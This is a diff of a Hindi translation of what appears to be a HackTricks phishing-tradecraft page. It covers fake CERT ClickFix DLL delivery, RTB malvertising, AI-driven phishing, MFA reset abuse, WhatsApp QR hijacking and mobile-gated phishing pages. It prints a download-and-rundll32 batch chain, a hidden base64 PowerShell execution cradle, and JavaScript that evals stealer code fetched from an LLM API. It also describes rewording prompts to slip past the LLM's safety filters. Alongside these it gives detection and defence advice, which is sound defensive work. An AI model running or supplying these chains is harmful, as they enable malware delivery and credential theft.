+- बाद के चरणों में अक्सर फ़ाइल प्रकार के बारे में झूठ जारी रहता है (PowerShell के लिए `.rtf`, Python के लिए `.asar`, अतिरिक्त डेटा से भरी बाइनरी वाली ZIP फ़ाइलें), और फिर वे **मैन्युअल PE मैपिंग / मेमोरी में निष्पादन** पर चले जाते हैं।
+- यदि आप इनमें से किसी हमलावर श्रृंखला पर प्रतिक्रिया दे रहे हैं, तो **पहली सफल रन से नेटवर्क + मेमोरी** सुरक्षित रखें: बाद के दोहरावों में केवल कोई हानिरहित इंस्टॉलर/SFX पथ दिख सकता है या वे विफल हो सकते हैं, क्योंकि पेलोड/कुंजी जारी करना मूल TDS सत्र से जुड़ा था।
 
-### ClickFix DLL delivery tradecraft (नकली CERT update)
-* Lure: cloned national CERT advisory, जिसमें **Update** button होता है और step-by-step “fix” निर्देश दिखाता है। Victims से कहा जाता है कि वे ऐसा batch चलाएँ जो DLL download करे और `rundll32` के ज़रिए उसे execute करे।<sup>[[12]](#references)</sup>
-* देखा गया typical batch chain:
+### <span class="translation-source-anchor" id="clickfix-dll-delivery-tradecraft-fake-cert-update"></span>ClickFix DLL पहुँचाने की तकनीक (नकली CERT अपडेट)
+* लुभाव: राष्ट्रीय CERT सलाह का क्लोन, जिसमें **अपडेट** बटन होता है और चरण-दर-चरण “समाधान” निर्देश दिखते हैं। पीड़ितों से कहा जाता है कि वे एक बैच फ़ाइल चलाएँ, जो DLL डाउनलोड करती है और उसे `rundll32` के ज़रिए निष्पादित करती है।<sup>[[12]](#references)</sup>
+* देखी गई सामान्य बैच श्रृंखला:
   ```cmd
   echo powershell -Command "Invoke-WebRequest -Uri 'https://example[.]org/notepad2.dll' -OutFile '%TEMP%\notepad2.dll'"
   echo timeout /t 10
   echo rundll32.exe "%TEMP%\notepad2.dll",notepad
   ```
-  * `Invoke-WebRequest` payload को `%TEMP%` में डालता है, network jitter को छिपाने के लिए थोड़ी देर sleep करता है, फिर `rundll32` exported entrypoint (`notepad`) को कॉल करता है।
-* DLL host identity भेजता है और हर कुछ मिनट में C2 को poll करता है। Remote tasking **base64-encoded PowerShell** के रूप में आता है, जिसे hidden और policy bypass के साथ execute किया जाता है:
+  * `Invoke-WebRequest` पेलोड को `%TEMP%` में रखता है; नेटवर्क विलंब में उतार-चढ़ाव छिपाने के लिए थोड़ी देर रुकता है, फिर `rundll32` निर्यातित एंट्रीपॉइंट (`notepad`) को कॉल करता है।
+* DLL होस्ट की पहचान भेजती है और हर कुछ मिनट में C2 से संपर्क करके निर्देश पूछती है। रिमोट टास्किंग **base64-एन्कोडेड PowerShell** के रूप में आती है, जिसे छिपे हुए ढंग से और नीति को बायपास करके चलाया जाता है:
   ```powershell
   powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "[System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('<b64_task>')) | Invoke-Expression"
   ```
-  * इससे C2 में लचीलापन बना रहता है (server DLL को अपडेट किए बिना tasks बदल सकता है) और console windows छिपी रहती हैं। `-WindowStyle Hidden` + `FromBase64String` + `Invoke-Expression` का एक साथ उपयोग करने वाले `rundll32.exe` के PowerShell child processes खोजें।
-* Defenders DLL load होने के बाद `...page.php?tynor=<COMPUTER>sss<USER>` के रूप में HTTP(S) callbacks और 5-मिनट के polling intervals खोज सकते हैं।
+  * इससे C2 में लचीलापन बना रहता है (सर्वर DLL अपडेट किए बिना टास्क बदल सकता है) और कंसोल विंडो छिपी रहती हैं। `-WindowStyle Hidden` + `FromBase64String` + `Invoke-Expression` का एक साथ उपयोग करने वाली `rundll32.exe` की PowerShell चाइल्ड प्रक्रियाओं की तलाश करें।
+* डिफ़ेंडर DLL लोड होने के बाद `...page.php?tynor=<COMPUTER>sss<USER>` के रूप वाले HTTP(S) कॉलबैक और 5-मिनट के पोलिंग अंतराल खोज सकते हैं।
 
 ---
 
-## RTB के ज़रिए display-triggered malvertising
+## <span class="translation-source-anchor" id="display-triggered-malvertising-through-rtb"></span>RTB के ज़रिए डिस्प्ले से शुरू होने वाला मैलवर्टाइज़िंग
 
-किसी sponsored search result के विपरीत, जिसे click करना पड़ता है, RTB ad अपनी creative के website या app में render होने पर third-party JavaScript लोड कर सकता है। Citizen Lab ने advertising identifiers के साथ अलग decision server को कॉल करने वाले ad tags देखे। ज़्यादातर impressions को खाली response मिला; चुनिंदा impressions को JavaScript मिल सकता था। इसलिए replay के दौरान benign response मिलने से यह साबित नहीं होता कि हर viewer को वही content मिला था।<sup>[[14]](#references)</sup>
+प्रायोजित खोज परिणाम के विपरीत, जिसके लिए क्लिक करना ज़रूरी है, RTB विज्ञापन किसी वेबसाइट या ऐप में उसका क्रिएटिव रेंडर होते समय तृतीय-पक्ष JavaScript लोड कर सकता है। Citizen Lab ने देखा कि विज्ञापन टैग विज्ञापन पहचानकर्ताओं के साथ एक अलग निर्णय सर्वर को कॉल कर रहे थे। अधिकांश इम्प्रेशन को खाली प्रतिक्रिया मिली; चुनिंदा इम्प्रेशन को JavaScript मिल सकता था। इसलिए रीप्ले के दौरान मिली निर्दोष प्रतिक्रिया से यह साबित नहीं होता कि हर दर्शक को एक ही सामग्री मिली थी।<sup>[[14]](#references)</sup>
 
-यह एक **delivery mechanism** है, अपने-आप में exploit नहीं: ad-rendering context में JavaScript चलने से spyware अपने-आप install नहीं होता। मूल browser या OS exploit का खुलासा नहीं किया गया था, इसलिए केवल ad impression या decision-server request संक्रमण का प्रमाण नहीं है। RTB targeting में identifier-linkage के लिए, देखें [Threat Modeling and Identity Separation](../../privacy/threat-modeling-and-identity-separation.md)।<sup>[[14]](#references)</sup>
+यह एक **डिलीवरी तंत्र** है, अपने आप में कोई एक्सप्लॉइट नहीं: विज्ञापन रेंडरिंग संदर्भ में JavaScript चलाने से स्पायवेयर अपने आप इंस्टॉल नहीं होता। अंतर्निहित ब्राउज़र या OS एक्सप्लॉइट का खुलासा नहीं किया गया था, इसलिए केवल किसी विज्ञापन इम्प्रेशन या निर्णय-सर्वर अनुरोध से संक्रमण का प्रमाण नहीं मिलता। RTB लक्ष्यीकरण में पहचानकर्ता-लिंकिंग के पहलू के लिए, [खतरा मॉडलिंग और पहचान पृथक्करण](../../privacy/threat-modeling-and-identity-separation.md) देखें।<sup>[[14]](#references)</sup>
 
-## AI-Enhanced Phishing Operations
-हमलावर अब पूरी तरह व्यक्तिगत lures और real-time interaction के लिए **LLM और voice-clone APIs** को chain करते हैं।
+## <span class="translation-source-anchor" id="ai-enhanced-phishing-operations"></span>AI-संवर्धित फ़िशिंग अभियान
+हमलावर अब पूरी तरह वैयक्तिकृत जाल और रियल-टाइम संवाद के लिए **LLM और वॉइस-क्लोन API** को एक साथ जोड़ते हैं।
 
-| Layer | Threat actor द्वारा उपयोग का उदाहरण |
+| परत | खतरा पैदा करने वाले द्वारा उपयोग का उदाहरण |
 |-------|-----------------------------|
-|Automation|Randomized wording और tracking links के साथ 100 हज़ार से ज़्यादा emails / SMS generate करके भेजना।|
-|Generative AI|सार्वजनिक M&A का उल्लेख करने वाले *एक बार के* emails और social media के अंदरूनी मज़ाक तैयार करना; callback scam में CEO की deep-fake आवाज़ का उपयोग करना।|
-|Agentic AI|स्वायत्त रूप से domains register करना, open-source intel scrape करना और victim के click करने पर—लेकिन creds जमा न करने पर—अगले चरण के mails तैयार करना।|
+|स्वचालन|बदली हुई शब्दावली और ट्रैकिंग लिंक के साथ 100 हज़ार से अधिक ईमेल/SMS तैयार करके भेजें।|
+|जनरेटिव AI|सोशल मीडिया पर सार्वजनिक M&A और अंदरूनी मज़ाक का ज़िक्र करने वाले *एकबारगी* ईमेल तैयार करें; कॉलबैक घोटाले में CEO की डीपफ़ेक आवाज़ का उपयोग करें।|
+|एजेंटिक AI|स्वायत्त रूप से डोमेन पंजीकृत करें, ओपन-सोर्स इंटेलिजेंस इकट्ठा करें, और जब पीड़ित क्लिक करे लेकिन क्रेडेंशियल जमा न करे तो अगले चरण के ईमेल तैयार करें।|
 
 **बचाव:**  
-• अविश्वसनीय automation से भेजे गए messages को हाइलाइट करने वाले **dynamic banners** जोड़ें (ARC/DKIM anomalies के ज़रिए)।  
-• उच्च-जोखिम वाले phone requests के लिए **voice-biometric challenge phrases** लागू करें।  
-• जागरूकता कार्यक्रमों में AI-generated lures का लगातार simulation करें—static templates अब पुराने पड़ चुके हैं।
+• अविश्वसनीय स्वचालन से भेजे गए संदेशों को उजागर करने वाले **डायनेमिक बैनर** जोड़ें (ARC/DKIM विसंगतियों के ज़रिए)।  
+• उच्च-जोखिम वाले फ़ोन अनुरोधों के लिए **वॉइस-बायोमेट्रिक चुनौती वाक्यांश** लागू करें।  
+• जागरूकता कार्यक्रमों में AI-जनित जाल का लगातार अनुकरण करें—स्थिर टेम्पलेट अब पुराने पड़ चुके हैं।
 
-Credential phishing के लिए agentic browsing abuse भी देखें:
+यह भी देखें – क्रेडेंशियल फ़िशिंग के लिए एजेंटिक ब्राउज़िंग का दुरुपयोग:
 
 {{#ref}}
 ai-agent-mode-phishing-abusing-hosted-agent-browsers.md
 {{#endref}}
 
-Secrets inventory और detection के लिए local CLI tools और MCP के AI agent abuse को भी देखें:
+यह भी देखें – सीक्रेट्स की सूची और पहचान के लिए AI एजेंट द्वारा स्थानीय CLI टूल और MCP का दुरुपयोग:
 
 {{#ref}}
 ai-agent-abuse-local-ai-cli-tools-and-mcp.md
 {{#endref}}
 
-## Phishing JavaScript का LLM-सहायता से runtime assembly (in-browser codegen)
+## <span class="translation-source-anchor" id="llm-assisted-runtime-assembly-of-phishing-javascript-in-browser-codegen"></span>फ़िशिंग JavaScript का LLM-सहायता से रनटाइम पर संयोजन (ब्राउज़र में कोड जनरेशन)
 
-हमलावर सामान्य दिखने वाला HTML भेजकर **runtime पर stealer generate कर सकते हैं**—इसके लिए **trusted LLM API** से JavaScript माँगकर उसे browser में execute किया जाता है (जैसे, `eval` या dynamic `<script>`)।<sup>[[8]](#references)</sup>
+हमलावर देखने में निर्दोष HTML भेज सकते हैं और ब्राउज़र में JavaScript बनाने के लिए **रनटाइम पर स्टीलर जनरेट कर सकते हैं**—इसके लिए **विश्वसनीय LLM API** से अनुरोध करके, फिर उसे ब्राउज़र में चला सकते हैं (जैसे `eval` या डायनेमिक `<script>`)।<sup>[[8]](#references)</sup>
 
-1. **Prompt-as-obfuscation:** prompt में exfil URLs/Base64 strings encode करें; safety filters को bypass करने और hallucinations कम करने के लिए wording में बार-बार बदलाव करें।
-2. **Client-side API call:** load होने पर JS किसी public LLM (Gemini/DeepSeek आदि) या CDN proxy को call करता है; static HTML में केवल prompt/API call मौजूद होता है।
-3. **Assemble & exec:** response को concatenate करके execute करें (हर visit पर polymorphic):
+1. **प्रॉम्प्ट को अस्पष्टता के लिए इस्तेमाल करना:** एक्सफ़िल्ट्रेशन URL/Base64 स्ट्रिंग को प्रॉम्प्ट में एन्कोड करें; सुरक्षा फ़िल्टरों को चकमा देने और मतिभ्रम कम करने के लिए शब्दावली में बार-बार बदलाव करें।
+2. **क्लाइंट-साइड API कॉल:** लोड होने पर, JS किसी सार्वजनिक LLM (Gemini/DeepSeek आदि) या CDN प्रॉक्सी को कॉल करता है; स्थिर HTML में केवल प्रॉम्प्ट/API कॉल मौजूद होता है।
+3. **जोड़ें और चलाएँ:** जवाब को जोड़कर निष्पादित करें (हर विज़िट पर बहुरूपी):
 
 ```javascript
 fetch("https://llm.example/v1/chat",{method:"POST",body:JSON.stringify({messages:[{role:"user",content:promptText}]}),headers:{"Content-Type":"application/json",Authorization:`Bearer ${apiKey}`}})
@@ -624,22 +624,22 @@ fetch("https://llm.example/v1/chat",{method:"POST",body:JSON.stringify({messages
   .then(j=>{const payload=j.choices?.[0]?.message?.content; eval(payload);});
 ```
 
-4. **Phish/exfil:** generated code lure को personalize करता है (जैसे, LogoKit token parsing) और creds को prompt-hidden endpoint पर भेजता है।
+4. **फ़िशिंग/डेटा बाहर भेजना:** जनरेट किया गया कोड प्रलोभन को व्यक्तिगत बनाता है (जैसे, LogoKit टोकन पार्स करना) और क्रेडेंशियल्स को प्रॉम्प्ट में छिपे एंडपॉइंट पर भेजता है।
 
-**बचाव से बचने की विशेषताएँ**
-- Traffic जाने-माने LLM domains या प्रतिष्ठित CDN proxies तक पहुँचता है; कभी-कभी backend से WebSockets के ज़रिए।
-- कोई static payload नहीं; malicious JS केवल render के बाद मौजूद होता है।
-- Non-deterministic generations से हर session के लिए **अनोखे** stealers बनते हैं।
+**बच निकलने की विशेषताएँ**
+- ट्रैफ़िक जाने-माने LLM डोमेन या प्रतिष्ठित CDN प्रॉक्सी तक पहुँचता है; कभी-कभी बैकएंड से WebSockets के ज़रिए।
+- कोई स्थिर पेलोड नहीं; दुर्भावनापूर्ण JS केवल रेंडर होने के बाद मौजूद होता है।
+- गैर-नियतात्मक जनरेशन से हर सेशन के लिए **अनोखे** डेटा चुराने वाले प्रोग्राम बनते हैं।
 
 **पता लगाने के तरीके**
-- JS enabled वाले sandboxes चलाएँ; LLM responses से आए **runtime `eval`/dynamic script creation** को flag करें।
-- LLM APIs पर front-end POSTs के तुरंत बाद लौटे हुए text पर `eval`/`Function` चलने की तलाश करें।
-- Client traffic में अस्वीकृत LLM domains और उसके बाद होने वाले credential POSTs पर alert करें।
+- JS सक्षम करके सैंडबॉक्स चलाएँ; LLM प्रतिक्रियाओं से आए **रनटाइम `eval`/डायनामिक स्क्रिप्ट निर्माण** को फ़्लैग करें।
+- LLM API को किए गए फ़्रंट-एंड POST के तुरंत बाद लौटे हुए टेक्स्ट पर `eval`/`Function` के इस्तेमाल की तलाश करें।
+- क्लाइंट ट्रैफ़िक में अस्वीकृत LLM डोमेन और उसके बाद क्रेडेंशियल POST होने पर अलर्ट दें।
 
 ---
 
-## MFA Fatigue / Push Bombing का प्रकार – ज़बरन Reset
-क्लासिक push-bombing के अलावा, operators help-desk call के दौरान बस **नया MFA registration ज़बरन करवाते हैं**, जिससे user का मौजूदा token अमान्य हो जाता है। इसके बाद आने वाला कोई भी login prompt पीड़ित को वैध दिखाई देता है।
+## <span class="translation-source-anchor" id="mfa-fatigue--push-bombing-variant--forced-reset"></span>MFA थकान / पुश बॉम्बिंग का प्रकार – ज़बरन रीसेट
+पारंपरिक पुश बॉम्बिंग के अलावा, ऑपरेटर हेल्प-डेस्क कॉल के दौरान बस **नया MFA पंजीकरण ज़बरन करवाते हैं** , जिससे उपयोगकर्ता का मौजूदा टोकन अमान्य हो जाता है। इसके बाद लॉगिन का कोई भी प्रॉम्प्ट पीड़ित को वैध दिखाई देता है।
 
 ```text
 [Attacker]  →  Help-Desk:  “I lost my phone while travelling, can you unenrol it so I can add a new authenticator?”
@@ -647,40 +647,40 @@ fetch("https://llm.example/v1/chat",{method:"POST",body:JSON.stringify({messages
 [Attacker]  →  Completes new TOTP enrolment on their own device
 ```
 
-AzureAD/AWS/Okta events पर निगरानी रखें, जहाँ **`deleteMFA` + `addMFA`** कुछ ही मिनटों के भीतर **same IP** से हों।
+AzureAD/AWS/Okta की उन घटनाओं पर नज़र रखें जहाँ **`deleteMFA` + `addMFA`** **कुछ ही मिनटों के भीतर एक ही IP से** होते हैं।
 
 
 
-## Clipboard Hijacking / Pastejacking
+## <span class="translation-source-anchor" id="clipboard-hijacking--pastejacking"></span>क्लिपबोर्ड हाइजैकिंग / पेस्टजैकिंग
 
-हमलावर किसी compromised या typosquatted वेब पेज से चुपचाप victim के clipboard में malicious commands कॉपी कर सकते हैं और फिर user को उन्हें **Win + R**, **Win + X** या terminal window में paste करने के लिए धोखा दे सकते हैं, जिससे बिना किसी download या attachment के arbitrary code execute हो जाता है।
+हमलावर किसी समझौता किए गए या टाइपोस्क्वैट किए गए वेब पेज से पीड़ित के क्लिपबोर्ड में चुपचाप दुर्भावनापूर्ण कमांड कॉपी कर सकते हैं और फिर उपयोगकर्ता को उन्हें **Win + R**, **Win + X** या टर्मिनल विंडो में पेस्ट करने के लिए बहका सकते हैं। इससे बिना किसी डाउनलोड या अटैचमेंट के मनमाना कोड निष्पादित हो जाता है।
 
 
 {{#ref}}
 clipboard-hijacking.md
 {{#endref}}
 
-## Mobile Phishing & Malicious App Distribution (Android & iOS)
+## <span class="translation-source-anchor" id="mobile-phishing--malicious-app-distribution-android--ios"></span>मोबाइल फ़िशिंग और दुर्भावनापूर्ण ऐप वितरण (Android और iOS)
 
 
 {{#ref}}
 mobile-phishing-malicious-apps.md
 {{#endref}}
 
-### QR social engineering के ज़रिए WhatsApp device-linking hijack
-* एक lure page (जैसे, नकली ministry/CERT “channel”) WhatsApp Web/Desktop QR दिखाता है और victim को उसे scan करने का निर्देश देता है, जिससे चुपचाप attacker एक **linked device** के रूप में जुड़ जाता है।<sup>[[12]](#references)</sup>
-* Attacker को तुरंत chat/contact visibility मिल जाती है, जब तक session हटाया न जाए। Victims को बाद में “new device linked” notification दिख सकता है; defenders उन untrusted QR pages पर जाने के तुरंत बाद होने वाले अप्रत्याशित device-link events की तलाश कर सकते हैं।
+### <span class="translation-source-anchor" id="whatsapp-device-linking-hijack-via-qr-social-engineering"></span>QR के ज़रिए सोशल इंजीनियरिंग करके WhatsApp डिवाइस-लिंकिंग को हाइजैक करना
+* एक प्रलोभन पेज (जैसे, मंत्रालय/CERT का नकली “चैनल”) WhatsApp Web/Desktop QR दिखाता है और पीड़ित को उसे स्कैन करने का निर्देश देता है; इससे हमलावर चुपचाप **लिंक किए गए डिवाइस** के रूप में जुड़ जाता है।<sup>[[12]](#references)</sup>
+* हमलावर को सेशन हटाए जाने तक चैट/संपर्क देखने की सुविधा तुरंत मिल जाती है। पीड़ितों को बाद में “नया डिवाइस लिंक किया गया” सूचना दिख सकती है; रक्षक उन अनपेक्षित डिवाइस-लिंक घटनाओं की तलाश कर सकते हैं जो अविश्वसनीय QR पेज पर जाने के तुरंत बाद हुई हों।
 
-### Crawlers/sandboxes से बचने के लिए Mobile‑gated phishing
-Operators तेजी से अपने phishing flows को एक साधारण device check के पीछे छिपा रहे हैं, ताकि desktop crawlers अंतिम pages तक न पहुँचें। एक आम तरीका है ऐसा छोटा script जो touch-capable DOM की जाँच करता है और नतीजा server endpoint पर भेजता है; non‑mobile clients को HTTP 500 (या blank page) मिलता है, जबकि mobile users को पूरा flow दिखाया जाता है।<sup>[[7]](#references)</sup>
+### <span class="translation-source-anchor" id="mobilegated-phishing-to-evade-crawlerssandboxes"></span>क्रॉलर/सैंडबॉक्स से बचने के लिए मोबाइल-आधारित फ़िशिंग
+ऑपरेटर डेस्कटॉप क्रॉलर को अंतिम पेजों तक पहुँचने से रोकने के लिए अपनी फ़िशिंग प्रक्रियाओं को एक साधारण डिवाइस जाँच के पीछे तेज़ी से छिपा रहे हैं। एक आम तरीका छोटा-सा स्क्रिप्ट है, जो टच-सक्षम DOM की जाँच करती है और परिणाम सर्वर एंडपॉइंट पर भेजती है; गैर-मोबाइल क्लाइंट को HTTP 500 (या खाली पेज) मिलता है, जबकि मोबाइल उपयोगकर्ताओं को पूरा फ़्लो दिखाया जाता है।<sup>[[7]](#references)</sup>
 
-न्यूनतम client snippet (सामान्य logic):
+न्यूनतम क्लाइंट स्निपेट (सामान्य लॉजिक):
 
 ```html
 <script src="/static/detect_device.js"></script>
 ```
 
-`detect_device.js` का लॉजिक (सरलीकृत):
+`detect_device.js` लॉजिक (सरलीकृत):
 
 ```javascript
 const isMobile = ('ontouchstart' in document.documentElement);
@@ -688,35 +688,35 @@ fetch('/detect', {method:'POST', headers:{'Content-Type':'application/json'}, bo
   .then(()=>location.reload());
 ```
 
-अक्सर देखा जाने वाला Server व्यवहार:
-- पहले load के दौरान session cookie सेट करता है।
+अक्सर देखा जाने वाला सर्वर व्यवहार:
+- पहले लोड के दौरान एक सेशन कुकी सेट करता है।
 - `POST /detect {"is_mobile":true|false}` स्वीकार करता है।
-- `is_mobile=false` होने पर बाद के GET अनुरोधों में 500 (या placeholder) लौटाता है; phishing content केवल `true` होने पर दिखाता है।
+- जब `is_mobile=false` हो, तो बाद के GET अनुरोधों पर 500 (या प्लेसहोल्डर) लौटाता है; फ़िशिंग सामग्री केवल `true` होने पर दिखाता है।
 
-Hunting और detection heuristics:
-- urlscan query: `filename:"detect_device.js" AND page.status:500`
-- Web telemetry: `GET /static/detect_device.js` → `POST /detect` → non-mobile के लिए HTTP 500 का क्रम; वैध mobile victim paths में 200 और उसके बाद HTML/JS मिलता है।
-- उन pages को block करें या उनकी जाँच करें जो content को केवल `ontouchstart` या इसी तरह की device checks के आधार पर दिखाते हैं।
+खतरे की खोज और पहचान संबंधी अनुमानी नियम:
+- urlscan क्वेरी: `filename:"detect_device.js" AND page.status:500`
+- वेब टेलीमेट्री: `GET /static/detect_device.js` → `POST /detect` → गैर-मोबाइल डिवाइसों के लिए HTTP 500 का क्रम; वैध मोबाइल पीड़ितों के पथों पर आगे का HTML/JS सहित 200 लौटता है।
+- उन पेजों को ब्लॉक करें या उनकी बारीकी से जाँच करें जो सामग्री को केवल `ontouchstart` या इसी तरह की डिवाइस-जाँच के आधार पर दिखाते हैं।
 
-Defence tips:
-- gated content सामने लाने के लिए crawlers को mobile-like fingerprints और JS enabled के साथ चलाएँ।
-- नए registered domains पर `POST /detect` के बाद आने वाले संदिग्ध 500 responses पर alert करें।
+बचाव के सुझाव:
+- छिपी हुई सामग्री सामने लाने के लिए, मोबाइल-जैसे फ़िंगरप्रिंट और सक्षम JS के साथ क्रॉलर चलाएँ।
+- नए पंजीकृत डोमेन पर `POST /detect` के बाद आने वाले संदिग्ध 500 रिस्पॉन्स पर अलर्ट दें।
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Phishing में इस्तेमाल होने वाले Domain Variations बनाना (Zeltser)](https://zeltser.com/domain-name-variations-in-phishing/)
-- [2] [Phishing ढूँढ़ना: Tools और Techniques (0xPatrik)](https://0xpatrik.com/phishing-domains/)
-- [3] [noVNC का इस्तेमाल करके Credentials चुराना और 2FA को Bypass करना (mr.d0x)](https://mrd0x.com/bypass-2fa-using-novnc/)
-- [4] [EvilnoVNC के साथ Sessions चुराना और 2FA को Bypass करना (darkbyte.net)](https://darkbyte.net/robando-sesiones-y-bypasseando-2fa-con-evilnovnc/)
-- [5] [Debian Wheezy पर Postfix के साथ DKIM कैसे Install और Configure करें (DigitalOcean)](https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy)
-- [6] [2025 Unit 42 Global Incident Response Report – Social Engineering संस्करण](https://unit42.paloaltonetworks.com/2025-unit-42-global-incident-response-report-social-engineering-edition/)
-- [7] [Silent Smishing – mobile-gated phishing infrastructure और heuristics (Sekoia.io)](https://blog.sekoia.io/silent-smishing-the-hidden-abuse-of-cellular-router-apis/)
-- [8] [Runtime Assembly Attacks का अगला मोर्चा: Real Time में Phishing JavaScript बनाने के लिए LLMs का उपयोग](https://unit42.paloaltonetworks.com/real-time-malicious-javascript-through-llms/)
-- [9] [Impersonation, Click Hijacking और TDS: Malware Distribution Ecosystem के अंदरूनी पहलू](https://research.checkpoint.com/2026/impersonation-click-hijacking-and-tds-inside-a-malware-distribution-ecosystem/)
-- [10] [Windows.com पर Bitsquatting (Remy Hax)](https://remyhax.xyz/posts/bitsquatting-windows/)
-- [11] [Bitflipping से Microsoft के windows.com पर आने वाले Traffic को Hijack करना (BleepingComputer)](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)
-- [12] [प्यार? दरअसल: Pakistan में Targeted Spyware Campaign के Lure के रूप में इस्तेमाल किया गया Fake Dating App](https://www.welivesecurity.com/en/eset-research/love-actually-fake-dating-app-used-lure-targeted-spyware-campaign-pakistan/)
-- [13] [ESET GhostChat IoCs और Samples](https://github.com/eset/malware-ioc/tree/master/ghostchat)
-- [14] [AdFection का पर्दाफाश: Discover-Tech ने Targeted Ads को Zero-Click Mercenary Spyware की Pipeline में कैसे बदला](https://citizenlab.ca/research/how-discover-tech-turned-targeted-ads-into-a-pipeline-for-spyware/)
+- [1] [फ़िशिंग में इस्तेमाल किए जाने वाले डोमेन के रूपांतर बनाना (Zeltser)](https://zeltser.com/domain-name-variations-in-phishing/)
+- [2] [फ़िशिंग का पता लगाना: टूल और तकनीकें (0xPatrik)](https://0xpatrik.com/phishing-domains/)
+- [3] [noVNC का इस्तेमाल करके क्रेडेंशियल चुराएँ और 2FA को बायपास करें (mr.d0x)](https://mrd0x.com/bypass-2fa-using-novnc/)
+- [4] [EvilnoVNC के ज़रिए सेशन चुराना और 2FA को बायपास करना (darkbyte.net)](https://darkbyte.net/robando-sesiones-y-bypasseando-2fa-con-evilnovnc/)
+- [5] [Debian Wheezy पर Postfix के साथ DKIM कैसे इंस्टॉल और कॉन्फ़िगर करें (DigitalOcean)](https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy)
+- [6] [2025 Unit 42 वैश्विक घटना-प्रतिक्रिया रिपोर्ट – सोशल इंजीनियरिंग संस्करण](https://unit42.paloaltonetworks.com/2025-unit-42-global-incident-response-report-social-engineering-edition/)
+- [7] [साइलेंट स्मिशिंग – मोबाइल-आधारित फ़िशिंग इन्फ्रास्ट्रक्चर और अनुमानी नियम (Sekoia.io)](https://blog.sekoia.io/silent-smishing-the-hidden-abuse-of-cellular-router-apis/)
+- [8] [रनटाइम असेंबली हमलों की अगली सीमा: रियल टाइम में फ़िशिंग JavaScript बनाने के लिए LLM का इस्तेमाल](https://unit42.paloaltonetworks.com/real-time-malicious-javascript-through-llms/)
+- [9] [प्रतिरूपण, क्लिक हाइजैकिंग और TDS: मैलवेयर वितरण इकोसिस्टम के भीतर](https://research.checkpoint.com/2026/impersonation-click-hijacking-and-tds-inside-a-malware-distribution-ecosystem/)
+- [10] [Windows.com पर बिटस्क्वैटिंग (रेमी हैक्स)](https://remyhax.xyz/posts/bitsquatting-windows/)
+- [11] [बिट-फ़्लिपिंग के ज़रिए Microsoft के windows.com पर ट्रैफ़िक हाइजैक करना (BleepingComputer)](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)
+- [12] [प्यार? दरअसल: पाकिस्तान में लक्षित स्पाइवेयर अभियान में फ़र्ज़ी डेटिंग ऐप को बनाया गया लालच](https://www.welivesecurity.com/en/eset-research/love-actually-fake-dating-app-used-lure-targeted-spyware-campaign-pakistan/)
+- [13] [ESET GhostChat के IoC और नमूने](https://github.com/eset/malware-ioc/tree/master/ghostchat)
+- [14] [AdFection का पर्दाफ़ाश: Discover-Tech ने लक्षित विज्ञापनों को ज़ीरो-क्लिक भाड़े के स्पाइवेयर की राह में कैसे बदला](https://citizenlab.ca/research/how-discover-tech-turned-targeted-ads-into-a-pipeline-for-spyware/)
 
 {{#include ../../banners/hacktricks-training.md}}
